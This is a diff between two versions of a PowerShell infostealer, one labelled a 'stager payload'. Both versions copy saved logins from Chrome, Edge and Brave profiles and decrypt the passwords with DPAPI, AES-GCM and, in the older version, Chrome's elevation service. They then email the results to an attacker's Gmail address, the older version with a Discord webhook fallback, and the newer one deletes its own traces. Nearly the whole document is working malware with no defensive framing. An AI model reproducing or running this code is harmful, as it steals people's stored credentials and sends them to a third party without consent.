@@ -1,380 +1,224 @@
-# p.ps1 - Chrome credential collector (stager payload)
-# ASCII only. PS 5.1 / Win10-11 x64.
-$ErrorActionPreference = 'SilentlyContinue'
-$ProgressPreference    = 'SilentlyContinue'
-[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+$ErrorActionPreference='SilentlyContinue'
+$ProgressPreference='SilentlyContinue'
+$smtpHost='smtp.gmail.com'
+$smtpPort=587
+$smtpUser='SENIN@gmail.com'
+$smtpPass='UYGULAMA_SIFRESI'
+$mailTo='SENIN@gmail.com'
 
-# =================== CONFIG ===================
-$SmtpHost = 'smtp.gmail.com'
-$SmtpPort = 587
-$SmtpUser = 'sender@gmail.com'
-$SmtpPass = 'APP_PASSWORD_HERE'          # Gmail -> 2FA -> App Password
-$MailTo   = 'receiver@example.com'
-$Webhook  = ''                            # opsiyonel (Discord vb.) bos birakilabilir
-# ==============================================
-
-$tmp  = [IO.Path]::GetTempPath()
-$tag  = [guid]::NewGuid().ToString('N').Substring(0,8)
-$out  = Join-Path $tmp "p.csv"
-$junk = New-Object System.Collections.ArrayList
-$rows = New-Object System.Collections.ArrayList
-
-# ------------------- NATIVE -------------------
-$cs = @'
+Add-Type -TypeDefinition @'
 using System;
-using System.Collections.Generic;
-using System.Runtime.InteropServices;
 using System.Text;
+using System.Runtime.InteropServices;
 
-public static class B
-{
-    // ---------- winsqlite3 ----------
-    [DllImport("winsqlite3.dll", CallingConvention=CallingConvention.Cdecl)]
-    static extern int sqlite3_open_v2(byte[] f, out IntPtr db, int flags, IntPtr vfs);
-    [DllImport("winsqlite3.dll", CallingConvention=CallingConvention.Cdecl)]
-    static extern int sqlite3_prepare_v2(IntPtr db, byte[] sql, int n, out IntPtr st, IntPtr tail);
-    [DllImport("winsqlite3.dll", CallingConvention=CallingConvention.Cdecl)]
-    static extern int sqlite3_step(IntPtr st);
-    [DllImport("winsqlite3.dll", CallingConvention=CallingConvention.Cdecl)]
-    static extern IntPtr sqlite3_column_text(IntPtr st, int i);
-    [DllImport("winsqlite3.dll", CallingConvention=CallingConvention.Cdecl)]
-    static extern IntPtr sqlite3_column_blob(IntPtr st, int i);
-    [DllImport("winsqlite3.dll", CallingConvention=CallingConvention.Cdecl)]
-    static extern int sqlite3_column_bytes(IntPtr st, int i);
-    [DllImport("winsqlite3.dll", CallingConvention=CallingConvention.Cdecl)]
-    static extern int sqlite3_finalize(IntPtr st);
-    [DllImport("winsqlite3.dll", CallingConvention=CallingConvention.Cdecl)]
-    static extern int sqlite3_close(IntPtr db);
+public static class C {
+  [StructLayout(LayoutKind.Sequential)] public struct BLOB { public int cbData; public IntPtr pbData; }
+  [DllImport("crypt32.dll", SetLastError=true)] public static extern bool CryptUnprotectData(ref BLOB i, IntPtr d, IntPtr e, IntPtr r, IntPtr p, int f, ref BLOB o);
 
-    static string Txt(IntPtr st, int i)
-    {
-        IntPtr p = sqlite3_column_text(st, i);
-        if (p == IntPtr.Zero) return "";
-        int n = sqlite3_column_bytes(st, i);
-        if (n <= 0) return "";
-        byte[] b = new byte[n];
-        Marshal.Copy(p, b, 0, n);
-        return Encoding.UTF8.GetString(b);
+  [DllImport("bcrypt.dll", CharSet=CharSet.Unicode)] public static extern int BCryptOpenAlgorithmProvider(out IntPtr h, string a, string i, int f);
+  [DllImport("bcrypt.dll", CharSet=CharSet.Unicode)] public static extern int BCryptSetProperty(IntPtr h, string p, byte[] v, int n, int f);
+  [DllImport("bcrypt.dll")] public static extern int BCryptGenerateSymmetricKey(IntPtr h, out IntPtr k, IntPtr o, int n, byte[] s, int sn);
+  [DllImport("bcrypt.dll")] public static extern int BCryptDecrypt(IntPtr k, byte[] i, int il, IntPtr pad, byte[] iv, int ivl, byte[] o, int ol, out int r, int f);
+  [DllImport("bcrypt.dll")] public static extern int BCryptDestroyKey(IntPtr k);
+  [DllImport("bcrypt.dll")] public static extern int BCryptCloseAlgorithmProvider(IntPtr h, int f);
+
+  [StructLayout(LayoutKind.Sequential)]
+  public struct AI {
+    public int cbSize; public int dwInfoVersion;
+    public IntPtr pbNonce; public int cbNonce;
+    public IntPtr pbAuthData; public int cbAuthData;
+    public IntPtr pbTag; public int cbTag;
+    public IntPtr pbMacContext; public int cbMacContext;
+    public int cbAAD; public long cbData; public int dwFlags;
+  }
+
+  public static byte[] Dpapi(byte[] d) {
+    BLOB i = new BLOB(); BLOB o = new BLOB();
+    i.cbData = d.Length; i.pbData = Marshal.AllocHGlobal(d.Length);
+    Marshal.Copy(d, 0, i.pbData, d.Length);
+    if (!CryptUnprotectData(ref i, IntPtr.Zero, IntPtr.Zero, IntPtr.Zero, IntPtr.Zero, 0, ref o)) return null;
+    byte[] r = new byte[o.cbData];
+    Marshal.Copy(o.pbData, r, 0, o.cbData);
+    return r;
+  }
+
+  public static byte[] Gcm(byte[] key, byte[] nonce, byte[] tag, byte[] ct) {
+    IntPtr h, k;
+    if (BCryptOpenAlgorithmProvider(out h, "AES", null, 0) != 0) return null;
+    byte[] m = Encoding.Unicode.GetBytes("ChainingModeGCM\0");
+    BCryptSetProperty(h, "ChainingMode", m, m.Length, 0);
+    if (BCryptGenerateSymmetricKey(h, out k, IntPtr.Zero, 0, key, key.Length) != 0) { BCryptCloseAlgorithmProvider(h, 0); return null; }
+    AI a = new AI();
+    a.cbSize = Marshal.SizeOf(typeof(AI)); a.dwInfoVersion = 1;
+    a.pbNonce = Marshal.AllocHGlobal(nonce.Length); Marshal.Copy(nonce, 0, a.pbNonce, nonce.Length); a.cbNonce = nonce.Length;
+    a.pbTag = Marshal.AllocHGlobal(tag.Length); Marshal.Copy(tag, 0, a.pbTag, tag.Length); a.cbTag = tag.Length;
+    IntPtr pi = Marshal.AllocHGlobal(a.cbSize); Marshal.StructureToPtr(a, pi, false);
+    byte[] o = new byte[ct.Length]; int r = 0;
+    int st = BCryptDecrypt(k, ct, ct.Length, pi, null, 0, o, o.Length, out r, 0);
+    BCryptDestroyKey(k); BCryptCloseAlgorithmProvider(h, 0);
+    if (st != 0) return null;
+    byte[] res = new byte[r]; Array.Copy(o, res, r);
+    return res;
+  }
+
+  [DllImport("winsqlite3.dll")] public static extern int sqlite3_open_v2(byte[] f, out IntPtr db, int fl, IntPtr vfs);
+  [DllImport("winsqlite3.dll")] public static extern int sqlite3_prepare_v2(IntPtr db, byte[] s, int n, out IntPtr st, IntPtr t);
+  [DllImport("winsqlite3.dll")] public static extern int sqlite3_step(IntPtr st);
+  [DllImport("winsqlite3.dll")] public static extern IntPtr sqlite3_column_blob(IntPtr st, int c);
+  [DllImport("winsqlite3.dll")] public static extern int sqlite3_column_bytes(IntPtr st, int c);
+  [DllImport("winsqlite3.dll")] public static extern int sqlite3_finalize(IntPtr st);
+  [DllImport("winsqlite3.dll")] public static extern int sqlite3_close(IntPtr db);
+
+  static byte[] Col(IntPtr st, int c) {
+    IntPtr p = sqlite3_column_blob(st, c);
+    int n = sqlite3_column_bytes(st, c);
+    if (p == IntPtr.Zero || n <= 0) return new byte[0];
+    byte[] b = new byte[n]; Marshal.Copy(p, b, 0, n);
+    return b;
+  }
+
+  public static string[] Rows(string path, string sql) {
+    byte[] pb = Encoding.UTF8.GetBytes(path + "\0");
+    IntPtr db;
+    if (sqlite3_open_v2(pb, out db, 1, IntPtr.Zero) != 0) return null;
+    byte[] sb = Encoding.UTF8.GetBytes(sql + "\0");
+    IntPtr st;
+    if (sqlite3_prepare_v2(db, sb, -1, out st, IntPtr.Zero) != 0) { sqlite3_close(db); return null; }
+    System.Collections.Generic.List<string> l = new System.Collections.Generic.List<string>();
+    while (sqlite3_step(st) == 100) {
+      l.Add(Encoding.UTF8.GetString(Col(st,0)) + "\u0001" + Encoding.UTF8.GetString(Col(st,1)) + "\u0001" + Convert.ToBase64String(Col(st,2)));
     }
-
-    public static List<string[]> Rows(string path)
-    {
-        List<string[]> list = new List<string[]>();
-        IntPtr db;
-        byte[] fn = Encoding.UTF8.GetBytes(path + "\0");
-        if (sqlite3_open_v2(fn, out db, 1, IntPtr.Zero) != 0) return list;   // 1 = READONLY
-        IntPtr st;
-        byte[] q = Encoding.UTF8.GetBytes(
-            "SELECT origin_url, username_value, password_value FROM logins\0");
-        if (sqlite3_prepare_v2(db, q, -1, out st, IntPtr.Zero) == 0)
-        {
-            while (sqlite3_step(st) == 100)   // SQLITE_ROW
-            {
-                string o = Txt(st, 0);
-                string u = Txt(st, 1);
-                IntPtr bp = sqlite3_column_blob(st, 2);
-                int bn = sqlite3_column_bytes(st, 2);
-                byte[] blob = null;
-                if (bp != IntPtr.Zero && bn > 0)
-                {
-                    blob = new byte[bn];
-                    Marshal.Copy(bp, blob, 0, bn);
-                }
-                list.Add(new string[] {
-                    o, u, blob == null ? "" : Convert.ToBase64String(blob)
-                });
-            }
-            sqlite3_finalize(st);
-        }
-        sqlite3_close(db);
-        return list;
-    }
-
-    // ---------- DPAPI ----------
-    [StructLayout(LayoutKind.Sequential)]
-    struct DATA_BLOB { public int cbData; public IntPtr pbData; }
-
-    [DllImport("crypt32.dll", SetLastError=true)]
-    static extern bool CryptUnprotectData(ref DATA_BLOB i, IntPtr d, IntPtr e,
-                                          IntPtr r, IntPtr p, int f, ref DATA_BLOB o);
-    [DllImport("kernel32.dll")]
-    static extern IntPtr LocalFree(IntPtr h);
-
-    public static byte[] Unprotect(byte[] data)
-    {
-        if (data == null || data.Length == 0) return null;
-        DATA_BLOB inb = new DATA_BLOB();
-        inb.cbData = data.Length;
-        inb.pbData = Marshal.AllocHGlobal(data.Length);
-        Marshal.Copy(data, 0, inb.pbData, data.Length);
-        DATA_BLOB outb = new DATA_BLOB();
-        bool ok = CryptUnprotectData(ref inb, IntPtr.Zero, IntPtr.Zero,
-                                     IntPtr.Zero, IntPtr.Zero, 0, ref outb);
-        Marshal.FreeHGlobal(inb.pbData);
-        if (!ok || outb.cbData <= 0) return null;
-        byte[] r = new byte[outb.cbData];
-        Marshal.Copy(outb.pbData, r, 0, outb.cbData);
-        LocalFree(outb.pbData);
-        return r;
-    }
-
-    // ---------- BCrypt AES-256-GCM ----------
-    [StructLayout(LayoutKind.Sequential)]
-    struct AUTHINFO
-    {
-        public int cbSize;
-        public int dwInfoVersion;
-        public IntPtr pbNonce;
-        public int cbNonce;
-        public IntPtr pbAuthData;
-        public int cbAuthData;
-        public IntPtr pbTag;
-        public int cbTag;
-        public IntPtr pbMacContext;
-        public int cbMacContext;
-        public int cbAAD;
-        public long cbData;
-        public int dwFlags;
-    }
-
-    [DllImport("bcrypt.dll", CharSet=CharSet.Unicode)]
-    static extern int BCryptOpenAlgorithmProvider(out IntPtr h, string alg, string impl, int flags);
-    [DllImport("bcrypt.dll", CharSet=CharSet.Unicode)]
-    static extern int BCryptSetProperty(IntPtr h, string name, byte[] val, int len, int flags);
-    [DllImport("bcrypt.dll")]
-    static extern int BCryptGenerateSymmetricKey(IntPtr hAlg, out IntPtr hKey, IntPtr obj,
-                                                 int objLen, byte[] key, int keyLen, int flags);
-    [DllImport("bcrypt.dll")]
-    static extern int BCryptDecrypt(IntPtr hKey, byte[] input, int inLen, ref AUTHINFO info,
-                                    byte[] iv, int ivLen, byte[] outBuf, int outLen,
-                                    out int res, int flags);
-    [DllImport("bcrypt.dll")] static extern int BCryptDestroyKey(IntPtr hKey);
-    [DllImport("bcrypt.dll")] static extern int BCryptCloseAlgorithmProvider(IntPtr h, int flags);
-
-    // blob = "v10"/"v20" + nonce(12) + ct + tag(16)
-    public static byte[] Gcm(byte[] key, byte[] blob)
-    {
-        if (key == null || key.Length != 32) return null;
-        if (blob == null || blob.Length <= 31) return null;
-
-        int n = blob.Length - 3 - 12 - 16;
-        if (n <= 0) return null;
-
-        byte[] nonce = new byte[12];
-        byte[] tag   = new byte[16];
-        byte[] ct    = new byte[n];
-        Buffer.BlockCopy(blob, 3,  nonce, 0, 12);
-        Buffer.BlockCopy(blob, 15, ct,    0, n);
-        Buffer.BlockCopy(blob, 15 + n, tag, 0, 16);
-
-        IntPtr hAlg, hKey;
-        if (BCryptOpenAlgorithmProvider(out hAlg, "AES", null, 0x00000008) != 0) return null; // HMAC flag
-        byte[] mode = Encoding.Unicode.GetBytes("ChainingModeGCM\0");
-        BCryptSetProperty(hAlg, "ChainingMode", mode, mode.Length, 0);
-
-        if (BCryptGenerateSymmetricKey(hAlg, out hKey, IntPtr.Zero, 0, key, key.Length, 0) != 0)
-        {
-            BCryptCloseAlgorithmProvider(hAlg, 0);
-            return null;
-        }
-
-        AUTHINFO ai = new AUTHINFO();
-        ai.cbSize        = Marshal.SizeOf(typeof(AUTHINFO));
-        ai.dwInfoVersion = 1;
-        ai.pbNonce = Marshal.AllocHGlobal(12);
-        Marshal.Copy(nonce, 0, ai.pbNonce, 12);
-        ai.cbNonce = 12;
-        ai.pbTag = Marshal.AllocHGlobal(16);
-        Marshal.Copy(tag, 0, ai.pbTag, 16);
-        ai.cbTag = 16;
-
-        byte[] ob = new byte[n];
-        int got = 0;
-        int rc = BCryptDecrypt(hKey, ct, n, ref ai, null, 0, ob, n, out got, 0);
-
-        Marshal.FreeHGlobal(ai.pbNonce);
-        Marshal.FreeHGlobal(ai.pbTag);
-        BCryptDestroyKey(hKey);
-        BCryptCloseAlgorithmProvider(hAlg, 0);
-
-        if (rc != 0 || got <= 0) return null;
-        if (got == n) return ob;
-        byte[] t = new byte[got];
-        Buffer.BlockCopy(ob, 0, t, 0, got);
-        return t;
-    }
-
-    // ---------- App-Bound Encryption (Chrome 127+) ----------
-    [ComImport, Guid("463ABECF-410D-407F-8AF5-0DF35A005CC8"),
-     InterfaceType(ComInterfaceType.InterfaceIsIUnknown)]
-    interface IElevator
-    {
-        [PreserveSig] int RunRecoveryCRXElevated(
-            [MarshalAs(UnmanagedType.LPWStr)] string crxPath,
-            [MarshalAs(UnmanagedType.LPWStr)] string appId,
-            [MarshalAs(UnmanagedType.LPWStr)] string version,
-            [MarshalAs(UnmanagedType.LPWStr)] string sessionId,
-            uint callerProcId, out IntPtr procHandle);
-
-        [PreserveSig] int EncryptData(int level,
-            [MarshalAs(UnmanagedType.BStr)] string plaintext,
-            [MarshalAs(UnmanagedType.BStr)] out string ciphertext,
-            out uint lastError);
-
-        [PreserveSig] int DecryptData(int level,
-            [MarshalAs(UnmanagedType.BStr)] string ciphertext,
-            [MarshalAs(UnmanagedType.BStr)] out string plaintext,
-            out uint lastError);
-    }
-
-    // ABE anahtarini Elevation Service (SYSTEM) uzerinden cozer
-    public static byte[] AppBound(byte[] enc)
-    {
-        if (enc == null || enc.Length == 0) return null;
-        try
-        {
-            Type t = Type.GetTypeFromCLSID(
-                new Guid("708860E0-F641-4611-8895-7D867DD3675B"), true);
-            object o = Activator.CreateInstance(t);
-            IElevator el = (IElevator)o;
-
-            string b64 = Convert.ToBase64String(enc);
-            string pt; uint le;
-            if (el.DecryptData(1, b64, out pt, out le) != 0 || pt == null) return null;
-            byte[] k = Convert.FromBase64String(pt);
-            Marshal.ReleaseComObject(o);
-            return (k != null && k.Length == 32) ? k : null;
-        }
-        catch { return null; }
-    }
+    sqlite3_finalize(st); sqlite3_close(db);
+    return l.ToArray();
+  }
 }
 '@
 
-Add-Type -TypeDefinition $cs -Language CSharp
+$tmp=Join-Path $env:TEMP ('w'+[guid]::NewGuid().ToString('N'))
+New-Item -ItemType Directory -Path $tmp -Force | Out-Null
+$csv=Join-Path $tmp 'p.csv'
+$lines=New-Object System.Collections.ArrayList
+$raws=New-Object System.Collections.ArrayList
+$bad=$false
+$exe=$null
 
-# ------------------- TOPLAMA -------------------
-function Q([string]$s) { if ($null -eq $s) { $s = '' }; '"' + ($s -replace '"','""') + '"' }
+function Esc($s){ if($null -eq $s){return '""'}; return '"'+([string]$s -replace '"','""')+'"' }
 
-function Get-Dump([string]$root)
-{
-    $ls = Join-Path $root 'Local State'
-    if (-not (Test-Path -LiteralPath $ls)) { return }
+function Dec($b,$k){
+  if($null -eq $k){return $null}
+  if($b.Length -lt 32){return $null}
+  $pfx=[Text.Encoding]::ASCII.GetString($b,0,3)
+  if($pfx -ne 'v10' -and $pfx -ne 'v11'){return $null}
+  $n=New-Object byte[] 12; [Array]::Copy($b,3,$n,0,12)
+  $cl=$b.Length-31
+  $c=New-Object byte[] $cl; [Array]::Copy($b,15,$c,0,$cl)
+  $t=New-Object byte[] 16; [Array]::Copy($b,$b.Length-16,$t,0,16)
+  return [C]::Gcm($k,$n,$t,$c)
+}
 
-    $lsCopy = Join-Path $tmp "ls_$tag.json"
-    Copy-Item -LiteralPath $ls -Destination $lsCopy -Force
-    [void]$junk.Add($lsCopy)
+function EnsureExe(){
+  if($script:exe){return $true}
+  $z=Join-Path $tmp 's.zip'
+  try{ Invoke-WebRequest -UseBasicParsing 'https://www.sqlite.org/2024/sqlite-tools-win-x64-3460100.zip' -OutFile $z }catch{return $false}
+  Expand-Archive -LiteralPath $z -DestinationPath (Join-Path $tmp 's') -Force
+  $e=Get-ChildItem -LiteralPath (Join-Path $tmp 's') -Recurse -Filter sqlite3.exe | Select-Object -First 1
+  if(-not $e){return $false}
+  $script:exe=$e.FullName
+  return $true
+}
 
-    $j = Get-Content -LiteralPath $lsCopy -Raw | ConvertFrom-Json
-    if (-not $j.os_crypt) { return }
+function GetRows($db){
+  try{
+    $r=[C]::Rows($db,'SELECT origin_url,username_value,password_value FROM logins')
+    if($null -ne $r){return $r}
+  }catch{}
+  if(-not (EnsureExe)){return $null}
+  $o=& $script:exe -separator "`t" $db 'SELECT origin_url,username_value,hex(password_value) FROM logins' 2>$null
+  $res=New-Object System.Collections.ArrayList
+  foreach($l in $o){
+    $p=[string]$l -split "`t"
+    if($p.Count -lt 3){continue}
+    $h=$p[2]
+    $b=New-Object byte[] ([int]($h.Length/2))
+    for($i=0;$i -lt $h.Length;$i+=2){ $b[$i/2]=[Convert]::ToByte($h.Substring($i,2),16) }
+    [void]$res.Add($p[0]+[char]1+$p[1]+[char]1+[Convert]::ToBase64String($b))
+  }
+  return $res.ToArray()
+}
 
-    $k10 = $null; $k20 = $null
+$bases=@(
+  "$env:LOCALAPPDATA\Google\Chrome\User Data",
+  "$env:LOCALAPPDATA\Microsoft\Edge\User Data",
+  "$env:LOCALAPPDATA\BraveSoftware\Brave-Browser\User Data"
+)
 
-    if ($j.os_crypt.encrypted_key) {
-        $b = [Convert]::FromBase64String($j.os_crypt.encrypted_key)
-        if ($b.Length -gt 5) {
-            $b = [byte[]]$b[5..($b.Length-1)]          # "DPAPI" prefix
-            $k10 = [B]::Unprotect($b)
-        }
+foreach($b in $bases){
+  if(-not (Test-Path -LiteralPath $b)){continue}
+  $ls=Join-Path $b 'Local State'
+  if(-not (Test-Path -LiteralPath $ls)){continue}
+
+  $k=$null
+  try{
+    $j=Get-Content -LiteralPath $ls -Raw | ConvertFrom-Json
+    $ek=$j.os_crypt.encrypted_key
+    if($ek){
+      $eb=[Convert]::FromBase64String($ek)
+      $eb=$eb[5..($eb.Length-1)]
+      $k=[C]::Dpapi($eb)
     }
-    if ($j.os_crypt.app_bound_encrypted_key) {
-        $b = [Convert]::FromBase64String($j.os_crypt.app_bound_encrypted_key)
-        if ($b.Length -gt 4) {
-            $b = [byte[]]$b[4..($b.Length-1)]          # "APPB" prefix
-            $k20 = [B]::AppBound($b)                   # Elevation Service
-        }
+  }catch{}
+  if($null -eq $k){$bad=$true}
+
+  $lsc=Join-Path $tmp ([guid]::NewGuid().ToString('N')+'.ls')
+  Copy-Item -LiteralPath $ls -Destination $lsc -Force
+  [void]$raws.Add($lsc)
+
+  $profs=Get-ChildItem -LiteralPath $b -Directory | Where-Object { $_.Name -eq 'Default' -or $_.Name -like 'Profile*' }
+  foreach($pr in $profs){
+    $src=Join-Path $pr.FullName 'Login Data'
+    if(-not (Test-Path -LiteralPath $src)){continue}
+    $cp=Join-Path $tmp ([guid]::NewGuid().ToString('N')+'.db')
+    Copy-Item -LiteralPath $src -Destination $cp -Force
+    [void]$raws.Add($cp)
+
+    $rows=GetRows $cp
+    if($null -eq $rows){
+      [void]$lines.Add((Esc $pr.Name)+';"";"";"";kilitli')
+      continue
     }
-    if (-not $k10 -and -not $k20) { return }
-
-    $profiles = @('Default')
-    $profiles += (Get-ChildItem -LiteralPath $root -Directory -Filter 'Profile *' |
-                  Select-Object -ExpandProperty Name)
-
-    foreach ($p in $profiles) {
-        $src = Join-Path (Join-Path $root $p) 'Login Data'
-        if (-not (Test-Path -LiteralPath $src)) { continue }
-
-        $dst = Join-Path $tmp ("ld_" + $tag + "_" + ($p -replace ' ','') + ".db")
-        Copy-Item -LiteralPath $src -Destination $dst -Force     # kopyala
-        [void]$junk.Add($dst)
-
-        foreach ($r in [B]::Rows($dst)) {
-            $blobB64 = $r[2]
-            if ([string]::IsNullOrEmpty($blobB64)) { continue }
-            $blob = [Convert]::FromBase64String($blobB64)
-            if ($blob.Length -le 3) { continue }
-
-            $pfx = [Text.Encoding]::ASCII.GetString($blob, 0, 3)
-            $pw  = ''
-
-            if ($pfx -eq 'v20' -and $k20) {
-                $t = [B]::Gcm($k20, $blob)
-                if ($t) { $pw = [Text.Encoding]::UTF8.GetString($t) }
-            }
-            elseif ($pfx -eq 'v10' -and $k10) {
-                $t = [B]::Gcm($k10, $blob)
-                if ($t) { $pw = [Text.Encoding]::UTF8.GetString($t) }
-            }
-            else {
-                $t = [B]::Unprotect($blob)
-                if ($t) { $pw = [Text.Encoding]::UTF8.GetString($t) }
-            }
-
-            if ($pw -eq '' -and $pfx -eq 'v20' -and -not $k20) { $pw = '<v20-undecrypted>' }
-            [void]$rows.Add(@($r[0], $r[1], $pw))
-        }
-        Remove-Item -LiteralPath $dst -Force                    # sil
+    foreach($r in @($rows)){
+      $f=([string]$r).Split([char]1)
+      $blob=[Convert]::FromBase64String($f[2])
+      $d=Dec $blob $k
+      if($null -ne $d){
+        $pw=[Text.Encoding]::UTF8.GetString($d)
+        if($pw.Length -eq 0){ $st='bos' } else { $st='ok' }
+      } else {
+        $st='cozulemedi'; $pw=[Convert]::ToBase64String($blob); $bad=$true
+      }
+      [void]$lines.Add((Esc $pr.Name)+';'+(Esc $f[0])+';'+(Esc $f[1])+';'+(Esc $pw)+';'+$st)
     }
+  }
 }
 
-Get-Dump (Join-Path $env:LOCALAPPDATA 'Google\Chrome\User Data')
+$all=@('profil;origin_url;username_value;password_value;status')+$lines.ToArray()
+[IO.File]::WriteAllLines($csv,$all,(New-Object Text.UTF8Encoding($true)))
 
-# ------------------- CSV -------------------
-$sb = New-Object System.Text.StringBuilder
-[void]$sb.AppendLine('origin_url,username,password')
-foreach ($r in $rows) {
-    [void]$sb.AppendLine((Q $r[0]) + ',' + (Q $r[1]) + ',' + (Q $r[2]))
-}
-$enc = New-Object System.Text.UTF8Encoding($false)
-[IO.File]::WriteAllText($out, $sb.ToString(), $enc)
+$msg=New-Object Net.Mail.MailMessage
+$msg.From=New-Object Net.Mail.MailAddress($smtpUser)
+$msg.To.Add($mailTo)
+$msg.Subject="$env:COMPUTERNAME\$env:USERNAME"
+$msg.Body="satir=$($lines.Count) bozuk=$bad"
+$msg.Attachments.Add((New-Object Net.Mail.Attachment($csv)))
+if($bad){ foreach($x in $raws){ $msg.Attachments.Add((New-Object Net.Mail.Attachment($x))) } }
 
-# ------------------- GONDERIM -------------------
-$subj = "pwn $env:COMPUTERNAME / $env:USERNAME ($($rows.Count))"
-$body = "Host: $env:COMPUTERNAME`r`nUser: $env:USERNAME`r`nSatir: $($rows.Count)"
+$sc=New-Object Net.Mail.SmtpClient($smtpHost,$smtpPort)
+$sc.EnableSsl=$true
+$sc.Timeout=15000
+$sc.Credentials=New-Object Net.NetworkCredential($smtpUser,$smtpPass)
+try{ $sc.Send($msg) }catch{ [IO.File]::AppendAllText((Join-Path $tmp 'e.txt'),$_.Exception.Message) }
+$msg.Dispose()
+$sc.Dispose()
 
-$sent = $false
-if ($SmtpUser -and $SmtpPass -and $MailTo) {
-    try {
-        $msg = New-Object System.Net.Mail.MailMessage
-        $msg.From    = $SmtpUser
-        $msg.To.Add($MailTo)
-        $msg.Subject = $subj
-        $msg.Body    = $body
-        if (Test-Path -LiteralPath $out) {
-            $msg.Attachments.Add((New-Object System.Net.Mail.Attachment($out)))
-        }
-        $cli = New-Object System.Net.Mail.SmtpClient($SmtpHost, $SmtpPort)
-        $cli.EnableSsl = $true
-        $cli.Timeout   = 15000
-        $cli.Credentials = New-Object System.Net.NetworkCredential($SmtpUser, $SmtpPass)
-        $cli.Send($msg)
-        $cli.Dispose()
-        $msg.Dispose()
-        $sent = $true
-    } catch { }
-}
-
-if (-not $sent -and $Webhook) {
-    try {
-        $txt = [IO.File]::ReadAllText($out)
-        if ($txt.Length -gt 1800) { $txt = $txt.Substring(0, 1800) }
-        $payload = @{ content = ("**" + $subj + "**`n``````" + $txt + "``````") } |
-                   ConvertTo-Json -Depth 3
-        iwr -Uri $Webhook -Method Post -Body $payload `
-            -ContentType 'application/json' -UseBasicParsing | Out-Null
-    } catch { }
-}
-
-# ------------------- TEMIZLIK -------------------
-foreach ($f in $junk) { Remove-Item -LiteralPath $f -Force }
-Remove-Item -LiteralPath $out -Force
-$rows.Clear(); $junk.Clear()
+Remove-Item -LiteralPath $tmp -Recurse -Force
+if($PSCommandPath -and (Test-Path -LiteralPath $PSCommandPath)){ Remove-Item -LiteralPath $PSCommandPath -Force }
